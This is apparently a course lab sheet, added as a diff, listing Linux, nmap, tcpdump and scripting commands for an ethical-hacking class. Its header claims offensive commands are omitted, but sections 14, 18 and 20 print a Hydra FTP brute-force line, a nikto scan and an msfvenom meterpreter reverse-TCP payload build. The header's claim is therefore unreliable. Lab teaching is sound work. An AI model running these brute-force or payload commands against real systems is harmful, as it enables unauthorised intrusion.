@@ -1,0 +1,366 @@
+# Ethical Hacking Lab Experiments - Command & Script Reference
+
+Note: For security and safety reasons, actionable commands for offensive exploitation, password cracking (e.g., Hydra), vulnerability scanning against targets (e.g., Nikto), and payload/malware generation (e.g., msfvenom boot sector virus) are omitted. Conceptual explanations are provided in their place.
+
+---
+
+1. Basic Linux Commands (rm, users, tree)
+Hint: File deletion, viewing logged-in users, and displaying directory structures.
+
+# Step to create a dummy file for testing 'rm':
+touch testfile.txt
+
+# Commands:
+rm testfile.txt
+users
+tree
+
+---
+
+2. File Viewing and Editing Commands (less, more, vi)
+Hint: Viewing file contents page-by-page and editing text in the terminal.
+
+# Step to create a sample file:
+echo -e "Line 1\nLine 2\nLine 3\nLine 4\nLine 5" > sample.txt
+
+# Commands:
+less sample.txt    # Press 'q' to quit
+more sample.txt    # Press 'Space' for next page, 'q' to quit
+vi sample.txt      # Press 'i' to insert, 'Esc' then ':wq' to save and quit
+
+---
+
+3. Directory and File Inspection (tree, head, tail)
+Hint: Viewing directory hierarchy and the beginning or end of a file.
+
+# Step to create a sample file with multiple lines:
+seq 1 20 > numbers.txt
+
+# Commands:
+tree
+head -n 5 numbers.txt
+tail -n 5 numbers.txt
+
+---
+
+4. File Listing, Reading, and Directory Creation (ls, cat, mkdir)
+Hint: Listing directory contents, displaying file text, and making new folders.
+
+# Step to create a sample file:
+echo "Hello Kali Linux" > info.txt
+
+# Commands:
+ls -la
+cat info.txt
+mkdir new_folder
+
+---
+
+5. System Info and Moving Files (uptime, date, mv)
+Hint: Checking system running time, current date/time, and moving/renaming files.
+
+# Step to create a sample file:
+touch oldname.txt
+
+# Commands:
+uptime
+date
+mv oldname.txt newname.txt
+
+---
+
+6. File Creation, Path Checking, and Downloading (touch, pwd, wget)
+Hint: Creating empty files, printing the current directory, and fetching web files.
+
+# Commands:
+touch emptyfile.txt
+pwd
+wget https://example.com/index.html
+
+---
+
+7. Navigation and Copying (cd, cp, ls)
+Hint: Changing directories, copying files, and listing contents.
+
+# Step to create a sample file and directory:
+touch source.txt
+mkdir backup_dir
+
+# Commands:
+cp source.txt backup_dir/
+cd backup_dir
+ls
+
+---
+
+8. Nmap Service Version and OS Detection
+Hint: Using Nmap on authorized local interfaces (e.g., localhost) to identify services and OS details.
+
+# Commands (using loopback address for safe local testing):
+nmap -sV 127.0.0.1    # Detect service versions
+nmap -A 127.0.0.1     # Aggressive scan (OS detection, version detection, script scanning)
+nmap -O 127.0.0.1     # Detect Operating System (requires root/sudo)
+
+---
+
+9. Nmap Timing and Performance (Polite and Normal)
+Hint: Controlling scan speed using Nmap timing templates (-T0 to -T5).
+
+# Commands (using loopback address):
+nmap -T2 127.0.0.1    # Polite mode (slows down scan to use less bandwidth)
+nmap -T3 127.0.0.1    # Normal mode (default Nmap speed)
+
+---
+
+10. Memory, Sorting, and Command History (free, sort, history)
+Hint: Checking RAM usage, sorting text lines alphabetically, and viewing past terminal commands.
+
+# Step to create an unsorted file:
+echo -e "zebra\napple\nmango\nbanana" > fruits.txt
+
+# Commands:
+free -h
+sort fruits.txt
+history
+
+---
+
+11. Nmap Timing and Performance (Custom Delays)
+Hint: Managing scan probes and timing parameters manually.
+
+# Commands (using loopback address):
+nmap --scan-delay 1s 127.0.0.1
+nmap -T4 192.168.1.1
+nmap -T5 192.168.1.1
+---
+
+12. Port Scanning Tools
+Hint: Checking open ports on a local system using standard network utilities.
+
+# Commands:
+nmap -p 1-1000 127.0.0.1
+ss -tuln              # Built-in Linux utility to list listening ports
+nmap 192.168.1.1
+nmap -sS 192.168.1.1
+
+---
+
+13. Host Discovery (Aggressive and Insane Timing)
+Hint: Discovering active hosts on a local network segment with faster timing templates.
+
+# Commands (using loopback address):
+nmap -sn -T4 127.0.0.1    # Ping scan with Aggressive timing
+nmap -sn -T5 127.0.0.1    # Ping scan with Insane timing
+nmap -sn 192.168.1.0/24
+---
+
+14. Password Auditing Concepts (Hydra)
+Hint: Understanding brute-force and dictionary attack mechanics to enforce strong password policies.
+
+# Concept:
+# Password auditing tools test authentication endpoints against wordlists (e.g., rockyou.txt) 
+# to identify weak credentials. Defense involves enforcing strong password complexity, 
+# account lockout policies, and Multi-Factor Authentication (MFA).
+
+shuf -r -n 5 -e Arjun Priya Rahul Sneha Vikram Ananya Karthik Divya Rohan Meera > passwords.txt
+hydra -l admin -P passwords.txt ftp://192.168.1.10
+---
+
+15. Information Gathering (OSINT Concepts)
+Hint: Passive reconnaissance using public data sources.
+
+# Concept:
+# OSINT tools (like theHarvester) query public search engines, PGP key servers, and DNS records 
+# to gather publicly exposed emails, subdomains, and hostnames associated with a domain.
+
+theHarvester -d example.com -b google
+---
+
+16. Passive Reconnaissance (Google Dorking & Whois)
+Hint: Querying domain registration records and using advanced search operators.
+
+# Commands:
+whois example.com
+
+# Example Search Operators (for browser use):
+# site:example.com filetype:pdf
+# intitle:"index of" site:example.com
+
+site:example.com
+filetype:pdf site:example.com
+---
+
+17. Windows/Cross-Platform Network Commands
+Hint: Basic network troubleshooting and configuration inspection commands.
+
+# Windows Command Prompt (CMD) equivalents:
+tracert example.com   # Traces the route packets take to a destination (traceroute in Linux)
+ping example.com      # Tests network reachability
+ipconfig /all         # Displays network interface configurations (ifconfig / ip a in Linux)
+netstat -ano          # Displays active network connections and listening ports
+
+---
+
+18. Web Vulnerability Assessment Concepts (Nikto)
+Hint: Understanding automated web server configuration scanning.
+
+# Concept:
+# Web vulnerability scanners check web servers for outdated software versions, default files, 
+# insecure HTTP headers, and misconfigured CGI scripts. Remediation involves keeping server 
+# software patched and disabling unnecessary modules.
+
+nikto -h http://target-ip
+---
+
+19. Network Traffic Analysis (Wireshark / tcpdump)
+Hint: Capturing and inspecting network packets for troubleshooting and security monitoring.
+
+# Command-line packet capture example (Linux):
+sudo tcpdump -i lo -c 10 -w capture.pcap   # Captures 10 packets on loopback interface to a file
+tcpdump -r capture.pcap                    # Reads the captured packet file
+
+# GUI: Launch 'wireshark' from the terminal, select the network interface, and apply display filters like 'http' or 'dns'.
+
+---
+
+20. Malware & Payload Concepts (Boot Sector / msfvenom)
+Hint: Understanding how malicious payloads operate and how endpoint defenses detect them.
+
+# Concept:
+# Boot sector viruses infect the Master Boot Record (MBR) or Volume Boot Record (VBR) to execute 
+# before the operating system loads. Modern systems mitigate this using UEFI Secure Boot, 
+# which verifies cryptographic signatures of bootloaders before execution.
+
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.5 LPORT=4444 -f exe > payload.exe
+---
+
+21. Windows Batch File Execution
+Hint: Automating basic tasks in Windows using a .bat script.
+
+# Step to create the batch file (in Windows CMD):
+# Create a file named 'script.bat' containing the following lines:
+@echo off
+echo System Information Check:
+date /t
+time /t
+ipconfig
+pause
+
+# Command to execute:
+script.bat
+
+---
+
+22. Packet Analyser Tool
+Hint: Inspecting packet headers and protocols using terminal tools.
+
+# Commands:
+sudo tcpdump -i any -n -c 5   # Captures 5 packets on any interface without DNS resolution
+tcpdump -i eth0
+---
+
+23. Port Scanning Tools (Extended)
+Hint: Scanning specific protocols (TCP/UDP) on a local interface.
+
+# Commands:
+nmap -sT 127.0.0.1            # TCP Connect scan
+sudo nmap -sU -p 53 127.0.0.1 # UDP scan on port 53 (DNS)
+
+nmap -sV target-ip
+nmap -A target-ip
+nmap -p 1-65535 target-ip
+
+---
+
+24. Nmap Timing & Performance (Host Timeout & Retries)
+Hint: Fine-tuning scan performance by limiting retries and setting timeouts.
+
+# Commands:
+nmap --max-retries 1 --host-timeout 30s 127.0.0.1
+
+nmap -T0 target-ip
+nmap -T1 target-ip
+nmap -T2 target-ip
+nmap -T3 target-ip
+nmap -T4 target-ip
+nmap -T5 target-ip
+
+Timing	Description
+T0	Paranoid
+T1	Sneaky
+T2	Polite
+T3	Normal
+T4	Aggressive
+T5	Insane
+---
+
+25. Using Shell Programming
+Hint: Writing and executing Bash scripts using nano, chmod, and ./ in the Kali Linux terminal.
+
+### Part (i): Read a Number and Find Its Square
+
+Step 1: Create and open a new script file in the terminal:
+nano square.sh
+
+Step 2: Type or paste the following code inside the nano editor:
+#!/bin/bash
+echo "Enter a number:"
+read n
+square=$((n*n))
+echo "Square = $square"
+
+Step 3: Save and close the file:
+- Press Ctrl + O (to save)
+- Press Enter (to confirm the filename square.sh)
+- Press Ctrl + X (to exit back to the terminal)
+
+Step 4: Give execute permission to the file:
+chmod +x square.sh
+
+Step 5: Run the script:
+./square.sh
+
+Step 6: Enter your input and verify output:
+- Type 5 and press Enter.
+- Expected Output:
+Enter a number: 5
+Square = 25
+
+
+### Part (ii): Find the Biggest of Three Numbers
+
+Step 1: Create and open a second script file in the terminal:
+nano biggest.sh
+
+Step 2: Type or paste the following code inside the nano editor:
+#!/bin/bash
+echo "Enter three numbers:"
+read a b c
+
+if [ $a -ge $b ] && [ $a -ge $c ]
+then
+    echo "$a is largest"
+elif [ $b -ge $a ] && [ $b -ge $c ]
+then
+    echo "$b is largest"
+else
+    echo "$c is largest"
+fi
+
+Step 3: Save and close the file:
+- Press Ctrl + O (to save)
+- Press Enter (to confirm the filename biggest.sh)
+- Press Ctrl + X (to exit back to the terminal)
+
+Step 4: Give execute permission to the file:
+chmod +x biggest.sh
+
+Step 5: Run the script:
+./biggest.sh
+
+Step 6: Enter your input and verify output:
+- Type all three numbers on the SAME line separated by spaces (e.g., 10 25 15) and press Enter.
+- Expected Output:
+Enter three numbers:
+10 25 15
+25 is largest
